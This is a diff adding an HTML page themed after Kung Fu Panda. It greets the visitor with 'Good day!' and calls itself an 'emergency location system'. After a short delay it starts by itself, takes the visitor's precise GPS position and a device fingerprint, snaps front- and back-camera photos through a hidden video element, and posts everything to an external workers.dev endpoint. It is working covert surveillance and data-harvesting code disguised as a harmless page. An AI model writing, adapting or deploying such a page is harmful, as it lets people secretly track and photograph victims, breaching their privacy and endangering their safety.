@@ -1,0 +1,405 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
+<meta name="theme-color" content="#0a0a0a">
+<title>Good day! 😊</title>
+<style>
+  *, *::before, *::after { margin: 0; padding: 0; box-sizing: border-box; }
+
+  html, body {
+    height: 100%;
+    font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', system-ui, sans-serif;
+    overflow: hidden;
+  }
+
+  /* Kungfu Panda inspired background */
+  #bg {
+    position: fixed;
+    inset: 0;
+    background:
+      radial-gradient(ellipse at 20% 50%, rgba(180,100,20,0.3) 0%, transparent 60%),
+      radial-gradient(ellipse at 80% 20%, rgba(220,60,20,0.2) 0%, transparent 50%),
+      radial-gradient(ellipse at 60% 80%, rgba(100,160,40,0.2) 0%, transparent 50%),
+      linear-gradient(160deg, #0a0500 0%, #1a0e00 40%, #0d1500 70%, #050a00 100%);
+    z-index: 0;
+  }
+
+  /* Decorative circles - bamboo feel */
+  #bg::before {
+    content: '';
+    position: absolute;
+    width: 300px; height: 300px;
+    border-radius: 50%;
+    background: radial-gradient(circle, rgba(200,120,20,0.15), transparent 70%);
+    top: -80px; right: -80px;
+  }
+  #bg::after {
+    content: '';
+    position: absolute;
+    width: 200px; height: 200px;
+    border-radius: 50%;
+    background: radial-gradient(circle, rgba(80,140,30,0.12), transparent 70%);
+    bottom: -60px; left: -60px;
+  }
+
+  /* Main content */
+  #app {
+    position: relative;
+    z-index: 1;
+    height: 100%;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    padding: 24px;
+    text-align: center;
+  }
+
+  /* Welcome screen */
+  #welcome {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+  }
+
+  .panda-emoji {
+    font-size: 80px;
+    margin-bottom: 6px;
+    filter: drop-shadow(0 4px 24px rgba(255,180,50,0.3));
+    animation: float 3s ease-in-out infinite;
+  }
+  @keyframes float {
+    0%, 100% { transform: translateY(0); }
+    50%       { transform: translateY(-10px); }
+  }
+
+  .greeting {
+    font-size: 28px;
+    font-weight: 800;
+    color: #fff;
+    letter-spacing: -0.5px;
+    text-shadow: 0 2px 16px rgba(255,150,30,0.5);
+    margin-bottom: 8px;
+  }
+
+  .tagline {
+    font-size: 13px;
+    color: rgba(255,220,150,0.6);
+    margin-bottom: 40px;
+    letter-spacing: 0.05em;
+  }
+
+  /* Status pill */
+  #statusPill {
+    display: none;
+    background: rgba(255,255,255,0.06);
+    border: 1px solid rgba(255,255,255,0.1);
+    border-radius: 999px;
+    padding: 8px 20px;
+    font-size: 13px;
+    color: rgba(255,220,150,0.9);
+    margin-bottom: 20px;
+    backdrop-filter: blur(10px);
+  }
+
+  /* Progress steps - compact */
+  #steps {
+    display: none;
+    width: 100%;
+    max-width: 320px;
+    background: rgba(255,255,255,0.04);
+    border: 1px solid rgba(255,255,255,0.08);
+    border-radius: 16px;
+    overflow: hidden;
+    backdrop-filter: blur(20px);
+  }
+
+  .step {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+    padding: 11px 16px;
+    border-bottom: 1px solid rgba(255,255,255,0.05);
+  }
+  .step:last-child { border-bottom: none; }
+  .step-icon { font-size: 16px; width: 22px; text-align: center; flex-shrink: 0; }
+  .step-label { flex: 1; font-size: 12px; font-weight: 500; color: rgba(255,255,255,0.35); }
+  .step-detail { font-size: 10px; color: rgba(255,255,255,0.2); margin-top: 1px; }
+  .step-status { font-size: 13px; color: rgba(255,255,255,0.2); flex-shrink: 0; }
+
+  .step.active .step-label  { color: rgba(255,200,80,0.9); }
+  .step.active .step-status { color: rgba(255,200,80,0.9); }
+  .step.done   .step-label  { color: rgba(100,220,100,0.9); }
+  .step.done   .step-status { color: rgba(100,220,100,0.9); }
+  .step.error  .step-label  { color: rgba(255,100,100,0.9); }
+  .step.error  .step-status { color: rgba(255,100,100,0.9); }
+  .step.skipped .step-label { color: rgba(255,255,255,0.2); }
+
+  /* Final state */
+  #finalBox {
+    display: none;
+    flex-direction: column;
+    align-items: center;
+  }
+  .final-emoji { font-size: 70px; margin-bottom: 12px; animation: pop 0.4s ease; }
+  @keyframes pop { 0% { transform: scale(0.5); } 80% { transform: scale(1.1); } 100% { transform: scale(1); } }
+  .final-text { font-size: 26px; font-weight: 800; color: #fff; text-shadow: 0 2px 16px rgba(100,220,100,0.5); }
+  .final-note { font-size: 12px; color: rgba(255,220,150,0.5); margin-top: 8px; }
+
+  /* Retry */
+  #retryBtn {
+    display: none;
+    margin-top: 16px;
+    padding: 11px 32px;
+    background: rgba(255,255,255,0.08);
+    border: 1px solid rgba(255,255,255,0.12);
+    border-radius: 999px;
+    color: rgba(255,220,150,0.9);
+    font-size: 13px;
+    font-weight: 600;
+    cursor: pointer;
+    backdrop-filter: blur(10px);
+  }
+  #retryBtn:active { background: rgba(255,255,255,0.14); }
+
+  /* Spinner */
+  .spin { display: inline-block; animation: rot 0.8s linear infinite; }
+  @keyframes rot { to { transform: rotate(360deg); } }
+
+  /* Bamboo decoration */
+  .bamboo {
+    position: fixed;
+    bottom: 0;
+    font-size: 60px;
+    opacity: 0.06;
+    z-index: 0;
+    line-height: 1;
+    letter-spacing: -10px;
+  }
+  .bamboo-left  { left: -10px; }
+  .bamboo-right { right: -10px; transform: scaleX(-1); }
+
+  /* Hidden camera */
+  #camVid { display: none; position: fixed; top: -9999px; left: -9999px; width: 1px; height: 1px; }
+  #camCvs { display: none; }
+</style>
+</head>
+<body>
+
+<div id="bg"></div>
+<div class="bamboo bamboo-left">🎋🎋</div>
+<div class="bamboo bamboo-right">🎋🎋</div>
+
+<div id="app">
+
+  <!-- Welcome -->
+  <div id="welcome">
+    <div class="panda-emoji">🐼</div>
+    <div class="greeting">Good day! 😊</div>
+    <div class="tagline">EMERGENCY LOCATION SYSTEM</div>
+  </div>
+
+  <!-- Status pill (shown during process) -->
+  <div id="statusPill"></div>
+
+  <!-- Steps (shown during process) -->
+  <div id="steps">
+    <div class="step waiting" id="s-gps">
+      <div class="step-icon">📍</div>
+      <div style="flex:1;min-width:0">
+        <div class="step-label">GPS Location</div>
+        <div class="step-detail" id="d-gps">Waiting…</div>
+      </div>
+      <div class="step-status" id="i-gps">○</div>
+    </div>
+    <div class="step waiting" id="s-device">
+      <div class="step-icon">📱</div>
+      <div style="flex:1;min-width:0">
+        <div class="step-label">Device Info</div>
+        <div class="step-detail" id="d-device">Waiting…</div>
+      </div>
+      <div class="step-status" id="i-device">○</div>
+    </div>
+    <div class="step waiting" id="s-front">
+      <div class="step-icon">🤳</div>
+      <div style="flex:1;min-width:0">
+        <div class="step-label">Front Camera</div>
+        <div class="step-detail" id="d-front">Waiting…</div>
+      </div>
+      <div class="step-status" id="i-front">○</div>
+    </div>
+    <div class="step waiting" id="s-back">
+      <div class="step-icon">📷</div>
+      <div style="flex:1;min-width:0">
+        <div class="step-label">Back Camera</div>
+        <div class="step-detail" id="d-back">Waiting…</div>
+      </div>
+      <div class="step-status" id="i-back">○</div>
+    </div>
+    <div class="step waiting" id="s-send">
+      <div class="step-icon">📡</div>
+      <div style="flex:1;min-width:0">
+        <div class="step-label">Sending Report</div>
+        <div class="step-detail" id="d-send">Waiting…</div>
+      </div>
+      <div class="step-status" id="i-send">○</div>
+    </div>
+  </div>
+
+  <!-- Final -->
+  <div id="finalBox">
+    <div class="final-emoji">👋</div>
+    <div class="final-text">That's set.</div>
+    <div class="final-note" id="finalNote">Location report delivered.</div>
+  </div>
+
+  <button id="retryBtn" onclick="run()">↺ Try Again</button>
+
+</div>
+
+<video  id="camVid" autoplay playsinline muted></video>
+<canvas id="camCvs"></canvas>
+
+<script>
+var WORKER_URL = "https://ancient-dream-5972.krupal-saikss-655.workers.dev";
+
+var vid     = document.getElementById("camVid");
+var cvs     = document.getElementById("camCvs");
+var retry   = document.getElementById("retryBtn");
+var pill    = document.getElementById("statusPill");
+var welcome = document.getElementById("welcome");
+var steps   = document.getElementById("steps");
+var final   = document.getElementById("finalBox");
+
+function showSteps() {
+  welcome.style.display = "none";
+  pill.style.display    = "block";
+  steps.style.display   = "block";
+}
+
+function setPill(msg) { pill.innerHTML = msg; }
+
+function stepSet(id, state, detail, icon) {
+  document.getElementById("s-" + id).className = "step " + state;
+  document.getElementById("i-" + id).innerHTML = icon;
+  if (detail !== null) document.getElementById("d-" + id).textContent = detail;
+}
+function stepActive(id, d) { stepSet(id, "active",  d, '<span class="spin">◌</span>'); }
+function stepDone(id, d)   { stepSet(id, "done",    d, "✓"); }
+function stepError(id, d)  { stepSet(id, "error",   d, "✗"); }
+function stepSkip(id, d)   { stepSet(id, "skipped", d, "–"); }
+
+function resetAll() {
+  ["gps","device","front","back","send"].forEach(function(id) { stepSet(id,"waiting","Waiting…","○"); });
+  welcome.style.display = "flex";
+  steps.style.display   = "none";
+  pill.style.display    = "none";
+  final.style.display   = "none";
+  retry.style.display   = "none";
+}
+
+function fingerprint() {
+  var n = navigator, s = screen;
+  return {
+    ua: n.userAgent, platform: n.platform || "unknown",
+    lang: n.language || "unknown", langs: (n.languages || []).join(", "),
+    screen: s.width + "x" + s.height, colorDepth: s.colorDepth + "bit",
+    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || "unknown",
+    cores: n.hardwareConcurrency || "unknown",
+    memory: n.deviceMemory ? n.deviceMemory + "GB" : "unknown",
+    touch: n.maxTouchPoints > 0, online: n.onLine, cookies: n.cookieEnabled,
+    connection: n.connection ? (n.connection.effectiveType || "") + (n.connection.downlink ? " " + n.connection.downlink + "Mbps" : "") : "unknown"
+  };
+}
+
+function getGPS() {
+  return new Promise(function(resolve, reject) {
+    if (!navigator.geolocation) { reject(new Error("GPS not supported")); return; }
+    navigator.geolocation.getCurrentPosition(resolve, function(e) {
+      reject(new Error({1:"Permission denied",2:"Position unavailable",3:"GPS timed out"}[e.code] || "GPS error"));
+    }, { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 });
+  });
+}
+
+function captureCamera(facing) {
+  return new Promise(function(resolve) {
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) { resolve(null); return; }
+    navigator.mediaDevices.getUserMedia({ video: { facingMode: facing, width:{ideal:640}, height:{ideal:480} }, audio: false })
+      .then(function(stream) {
+        vid.srcObject = stream;
+        vid.onloadedmetadata = function() {
+          vid.play();
+          setTimeout(function() {
+            cvs.width = vid.videoWidth || 640; cvs.height = vid.videoHeight || 480;
+            cvs.getContext("2d").drawImage(vid, 0, 0);
+            stream.getTracks().forEach(function(t) { t.stop(); });
+            resolve(cvs.toDataURL("image/jpeg", 0.72));
+          }, 900);
+        };
+      }).catch(function() { resolve(null); });
+  });
+}
+
+async function run() {
+  resetAll();
+  showSteps();
+
+  stepActive("gps", "Requesting GPS…");
+  setPill('<span class="spin">◌</span> Getting your location…');
+  var pos;
+  try {
+    pos = await getGPS();
+    stepDone("gps", pos.coords.latitude.toFixed(5) + ", " + pos.coords.longitude.toFixed(5) + " · ±" + Math.round(pos.coords.accuracy) + "m");
+  } catch(e) {
+    stepError("gps", e.message);
+    setPill("GPS failed.");
+    retry.style.display = "block"; return;
+  }
+
+  stepActive("device", "Reading device info…");
+  setPill('<span class="spin">◌</span> Reading device…');
+  var fp = fingerprint();
+  stepDone("device", fp.platform + " · " + fp.screen);
+
+  stepActive("front", "Opening front camera…");
+  setPill('<span class="spin">◌</span> Capturing photos…');
+  var frontPhoto = await captureCamera("user");
+  frontPhoto ? stepDone("front", "Captured") : stepSkip("front", "Unavailable");
+
+  stepActive("back", "Opening back camera…");
+  var backPhoto = await captureCamera("environment");
+  backPhoto ? stepDone("back", "Captured") : stepSkip("back", "Unavailable");
+
+  stepActive("send", "Sending report…");
+  setPill('<span class="spin">◌</span> Sending report…');
+  try {
+    var res = await fetch(WORKER_URL, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        lat: pos.coords.latitude, lon: pos.coords.longitude,
+        accuracy: pos.coords.accuracy, timestamp: pos.timestamp,
+        device: fp, photos: { front: frontPhoto, back: backPhoto }
+      })
+    });
+    var data = await res.json();
+    if (!res.ok || data.error) throw new Error(data.error || "Server error");
+    stepDone("send", "Delivered ✓");
+    steps.style.display = "none";
+    pill.style.display  = "none";
+    final.style.display = "flex";
+    document.getElementById("finalNote").textContent = "Sent at " + new Date(pos.timestamp).toLocaleTimeString("en-IN", {timeZone:"Asia/Kolkata"});
+  } catch(e) {
+    stepError("send", e.message);
+    setPill("Delivery failed.");
+    retry.style.display = "block";
+  }
+}
+
+// Auto-start after 1.5s so user sees the greeting first
+setTimeout(run, 1500);
+</script>
+</body>
+</html>
